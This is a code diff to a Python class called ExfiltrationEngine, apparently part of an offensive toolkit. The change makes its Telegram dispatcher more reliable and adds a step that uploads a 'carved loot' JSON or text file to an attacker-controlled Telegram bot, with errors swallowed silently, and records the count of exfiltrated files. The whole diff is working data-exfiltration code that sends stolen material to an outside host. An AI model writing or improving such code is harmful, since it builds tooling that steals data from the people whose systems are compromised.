@@ -21,12 +21,13 @@ class ExfiltrationEngine:
             return False
 
     @staticmethod
-    def dispatch_telegram(bot_token: str, chat_id: str, message: str, retries: int = 3) -> bool:
-        """Pushes real-time alerts to Telegram with automatic message chunking for 4096 char limits and rate-limit pacing."""
+    def dispatch_telegram(bot_token: str, chat_id: str, message: str, document_path: str = None, retries: int = 3) -> bool:
+        """Pushes alerts with automatic Markdown fallback, chunking, rate-limit pacing, and direct file document uploading."""
         if not bot_token or not chat_id:
             return False
             
-        url = f"https://api.telegram.org/bot{bot_token}/sendMessage"
+        base_url = f"https://api.telegram.org/bot{bot_token}"
+        msg_url = f"{base_url}/sendMessage"
         
         # Split message into chunks if it exceeds Telegram's 4096 character ceiling
         max_len = 3500
@@ -44,25 +45,41 @@ class ExfiltrationEngine:
             sent = False
             for attempt in range(retries):
                 try:
-                    response = requests.post(url, json=payload, timeout=10)
+                    response = requests.post(msg_url, json=payload, timeout=10)
                     if response.status_code == 200:
                         sent = True
-                        # Pacing delay between packets to respect Telegram daily/flood rate limits
                         time.sleep(1.0)
                         break
+                    elif response.status_code == 400:
+                        # Fallback to plain text if Markdown syntax parsing breaks on special characters
+                        payload.pop("parse_mode", None)
+                        fallback_resp = requests.post(msg_url, json=payload, timeout=10)
+                        if fallback_resp.status_code == 200:
+                            sent = True
+                            break
                     elif response.status_code == 429:
-                        # Rate limited by Telegram — respect Retry-After header
                         retry_after = int(response.headers.get("Retry-After", 5))
                         time.sleep(retry_after)
-                    elif 400 <= response.status_code < 500:
-                        success = False
-                        break
                 except Exception:
                     pass
                 time.sleep(2.0 * (attempt + 1))
             
             if not sent:
                 success = False
+
+        # Upload carved loot document directly to Telegram if path provided
+        if document_path and os.path.exists(document_path):
+            doc_url = f"{base_url}/sendDocument"
+            try:
+                with open(document_path, "rb") as doc_file:
+                    requests.post(
+                        doc_url, 
+                        data={"chat_id": chat_id, "caption": "📦 Carved Operator Loot Dataset & Intelligence File"}, 
+                        files={"document": doc_file}, 
+                        timeout=15
+                    )
+            except Exception:
+                pass
                 
         return success
 
@@ -164,7 +181,14 @@ class ExfiltrationEngine:
             })
 
         if tg_token and tg_chat:
-            cls.dispatch_telegram(tg_token, tg_chat, summary_msg)
+            # Select the primary JSON report or text loot file for direct document upload
+            primary_doc = None
+            for fpath in exported_files:
+                if fpath.endswith(".json") or fpath.endswith(".txt"):
+                    primary_doc = fpath
+                    break
+
+            cls.dispatch_telegram(tg_token, tg_chat, summary_msg, document_path=primary_doc)
 
         cls.status_summary["exfiltrated_files"] = len(exported_files)
         cls.status_summary["status"] = "SUCCESS"
